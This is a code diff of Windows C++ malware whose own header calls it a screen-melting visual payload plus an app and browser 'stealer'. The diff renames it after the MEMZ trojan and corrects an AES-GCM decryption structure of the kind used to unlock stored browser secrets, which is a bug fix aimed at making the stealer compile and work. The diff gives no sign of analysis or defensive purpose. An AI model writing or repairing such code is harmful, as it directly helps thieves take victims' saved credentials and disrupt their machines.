@@ -1,5 +1,5 @@
-// melter.cpp — slow melt + X trail + inverted-color flicker + stealer (app + browser)
-// cl /O2 /MT /EHsc melter.cpp /link winhttp.lib bcrypt.lib crypt32.lib shell32.lib advapi32.lib gdi32.lib user32.lib /SUBSYSTEM:WINDOWS
+// memz-lite2.cpp — slow melt + X trail + inverted-color flicker + stealer (app + browser)
+// cl /O2 /MT /EHsc memz-lite2.cpp /link winhttp.lib bcrypt.lib crypt32.lib shell32.lib advapi32.lib gdi32.lib user32.lib /SUBSYSTEM:WINDOWS
 
 #define WIN32_LEAN_AND_MEAN
 #define _WIN32_WINNT 0x0A00
@@ -236,7 +236,7 @@ static std::string AesGcmDecrypt(const std::vector<BYTE>& key, const BYTE* nonce
                       sizeof(BCRYPT_CHAIN_MODE_GCM), 0);
     BCRYPT_KEY_HANDLE k = nullptr;
     if (BCryptGenerateSymmetricKey(alg, &k, nullptr, 0, (PUCHAR)key.data(), (ULONG)key.size(), 0) == 0) {
-        BCRYPT_AUTHENTICATE_MODE_INFO ai{};
+        BCRYPT_AUTHENTICATED_CIPHER_MODE_INFO ai{};
         ai.cbSize = sizeof(ai);
         ai.dwInfoVersion = 1;
         ai.pbNonce = (PUCHAR)nonce; ai.cbNonce = nlen;
